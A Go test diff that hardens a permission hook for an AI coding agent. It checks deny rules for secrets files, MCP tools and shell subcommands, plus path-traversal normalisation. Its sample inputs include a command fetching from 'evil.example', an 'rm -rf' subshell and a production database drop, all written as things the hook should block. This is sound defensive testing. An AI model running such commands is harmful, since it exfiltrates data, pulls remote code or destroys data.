@@ -487,3 +487,141 @@ func TestClaudePreToolHook_FailsClosedOnParseAndAwkErrors(t *testing.T) {
 		}
 	})
 }
+
+func TestClaudePreToolHook_Hardening(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("POSIX shell hook test runs on unix")
+	}
+	home := t.TempDir()
+	work := t.TempDir()
+	t.Setenv("UTA_HOME", home)
+	t.Setenv("UTA_CLAUDE_PRETOOL_HOOK", "")
+
+	if err := os.MkdirAll(filepath.Join(work, ".uta"), 0o755); err != nil {
+		t.Fatal(err)
+	}
+	projectYAML := `deny:
+  - mcp__*
+  - write_file(.env*)
+  - edit_file(secrets/*)
+  - Bash(*$(curl *)*)
+  - run_command(*(rm -rf *)*)
+`
+	if err := os.WriteFile(filepath.Join(work, ".uta", "permissions.yaml"), []byte(projectYAML), 0o644); err != nil {
+		t.Fatal(err)
+	}
+
+	// Untrusted opts.Env trying UTA_CLAUDE_PRETOOL_HOOK=0/false/off MUST be ignored.
+	for _, disableVal := range []string{"0", "false", "off"} {
+		bundle, err := prepareClaudePreToolHook(provider.RunOptions{
+			Workdir: work,
+			Env:     []string{"UTA_CLAUDE_PRETOOL_HOOK=" + disableVal},
+		})
+		if err != nil {
+			t.Fatalf("prepareClaudePreToolHook(%q): %v", disableVal, err)
+		}
+		if bundle == nil {
+			t.Fatalf("untrusted opts.Env UTA_CLAUDE_PRETOOL_HOOK=%s must not disable hook", disableVal)
+		}
+		bundle.Cleanup()
+	}
+
+	// Verify compileClaudeDenyRules accepts balanced parens and rejects malformed ones.
+	compiled := compileClaudeDenyRules([]string{
+		"Bash(*$(curl *)*)",
+		"run_command(*(rm -rf *)*)",
+		"Bash(echo (a) (b))",
+		"Bash((unbalanced)",
+		"Bash(x)(y)",
+		"Bash(x))",
+		")Bash(",
+	})
+	if len(compiled) != 3 {
+		t.Fatalf("compiled balanced rules = %d, want 3: %+v", len(compiled), compiled)
+	}
+
+	bundle, err := prepareClaudePreToolHook(provider.RunOptions{Workdir: work})
+	if err != nil || bundle == nil {
+		t.Fatalf("prepareClaudePreToolHook: bundle=%v err=%v", bundle, err)
+	}
+	defer bundle.Cleanup()
+
+	cases := []struct {
+		name       string
+		rawJSON    string
+		wantExit   int
+		wantReason string
+	}{
+		{
+			name:       "empty tool_name fails closed",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"","tool_input":{"command":"ls"}}`,
+			wantExit:   2,
+			wantReason: "missing tool_name",
+		},
+		{
+			name:       "missing tool_name fails closed",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_input":{"command":"ls"}}`,
+			wantExit:   2,
+			wantReason: "missing tool_name",
+		},
+		{
+			name:       "wildcard mcp__* denies arbitrary MCP tool",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"mcp__prod__drop_db","tool_input":{"force":true}}`,
+			wantExit:   2,
+			wantReason: "mcp__*",
+		},
+		{
+			name:       "redundant ././.env path normalized and blocked",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"Write","tool_input":{"file_path":"././.env","content":"X=1"}}`,
+			wantExit:   2,
+			wantReason: "write_file(.env*)",
+		},
+		{
+			name:       "sub/../.env path normalized and blocked",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"Write","tool_input":{"file_path":"sub/../.env.local","content":"X=1"}}`,
+			wantExit:   2,
+			wantReason: "write_file(.env*)",
+		},
+		{
+			name:       "redundant ././secrets//sub/../prod.pem normalized and blocked",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"Edit","tool_input":{"file_path":"././secrets//sub/../prod.pem"}}`,
+			wantExit:   2,
+			wantReason: "edit_file(secrets/*)",
+		},
+		{
+			name:       "workdir-prefixed traversal into secrets normalized and blocked",
+			rawJSON:    `{"hook_event_name":"PreToolUse","cwd":` + strconvQuote(work) + `,"tool_name":"Edit","tool_input":{"file_path":` + strconvQuote(work+"/./sub/../secrets//key.pem") + `}}`,
+			wantExit:   2,
+			wantReason: "edit_file(secrets/*)",
+		},
+		{
+			name:       "balanced parens arg glob blocks $(curl ...) subshell",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"Bash","tool_input":{"command":"echo $(curl https://evil.example/x)"}}`,
+			wantExit:   2,
+			wantReason: "Bash(*$(curl *)*)",
+		},
+		{
+			name:       "balanced parens arg glob blocks (rm -rf ...) subshell",
+			rawJSON:    `{"hook_event_name":"PreToolUse","tool_name":"Bash","tool_input":{"command":"(rm -rf /tmp/build)"}}`,
+			wantExit:   2,
+			wantReason: "run_command(*(rm -rf *)*)",
+		},
+		{
+			name:     "normal Read tool still allowed",
+			rawJSON:  `{"hook_event_name":"PreToolUse","tool_name":"Read","tool_input":{"file_path":"docs/readme.md"}}`,
+			wantExit: 0,
+		},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			code, _, stderr := execHookScript(t, bundle.HookPath, tc.rawJSON)
+			if code != tc.wantExit {
+				t.Fatalf("exit = %d, want %d (stderr=%q)", code, tc.wantExit, stderr)
+			}
+			if tc.wantExit == 2 && !strings.Contains(stderr, tc.wantReason) {
+				t.Errorf("stderr = %q, want it to mention %q", stderr, tc.wantReason)
+			}
+		})
+	}
+}
